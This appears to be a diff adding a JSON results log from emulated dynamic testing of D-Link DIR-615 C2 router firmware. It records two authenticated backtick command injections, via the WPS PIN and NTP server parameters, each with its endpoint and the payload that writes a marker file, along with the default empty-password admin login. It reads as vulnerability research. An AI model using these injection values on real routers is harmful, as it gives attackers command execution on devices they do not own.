@@ -1,0 +1,43 @@
+{
+  "schema": "dlink-dir615c2-dynamic-results/1",
+  "date": "2026-12-25",
+  "runtime": "Mango mango.dynamic.dynamic_runner chroot+qemu-mips (native; no fwmap runtime)",
+  "login": "admin / empty password via login.asp frontend base64 fields; POST /login.cgi -> 200 + redirect index.asp",
+  "dynamic_hits": [
+    {
+      "scenario": "wps_pin_command_injection",
+      "function": "sub_411B48",
+      "endpoint": "/set_sta_enrollee_pin.cgi",
+      "param": "wps_sta_enrollee_pin",
+      "tested": "authenticated POST with backtick `/bin/echo PWNED>/tmp/d615_wps_marker`",
+      "http": 200,
+      "marker": true,
+      "exit_code_after": -11,
+      "reproduced": "twice (manual + formal module run)",
+      "related_cve": "CVE-2020-10213 (NVD describes same param/endpoint on DIR-825 Rev.B 2.10 and TEW-632BRP; CPE does not list DIR-615 C2 3.03RUB21beta06)"
+    },
+    {
+      "scenario": "ntp_server_command_injection",
+      "function": "sub_411EC4",
+      "endpoint": "/ntp_sync.cgi",
+      "param": "ntp_server",
+      "tested": "authenticated POST with backtick `/bin/echo PWNED>/tmp/d615_ntp_marker`",
+      "http": 200,
+      "marker": true,
+      "exit_code_after": -11,
+      "reproduced": "twice (manual + formal module run)",
+      "related_cve": "CVE-2020-10214 describes long ntp_server stack overflow on DIR-825 Rev.B 2.10; our DIR-615 hit is backtick command injection (same param/route, different mechanism from that buffer overflow)"
+    }
+  ],
+  "other_probes": [
+    "l2tp_disconnect.cgi, ipv6_pppoe_disconnect.cgi, ntp_sync.cgi, client_pin.cgi: authenticated POST returned200 and service stayed alive for normal values",
+    "CVE-2021-37388 ping_ipaddr /ping_response.cgi: lengths 500..20000 returned200, service alive; not reproduced on 3.03RUB21beta06"
+  ],
+  "not_done": [
+    "restart.cgi not tested (expected restart side effect)",
+    "set_basic_api no endpoint mapped",
+    "read_ipv6addr only registered handler no endpoint"
+  ],
+  "tools": "new mango/dynamic/dir615c2_runtime.py; tests test_dir615c2_runtime.py",
+  "note": "qemu SIGSEGV after command marker; marker is command-execution evidence, not simply a crash"
+}
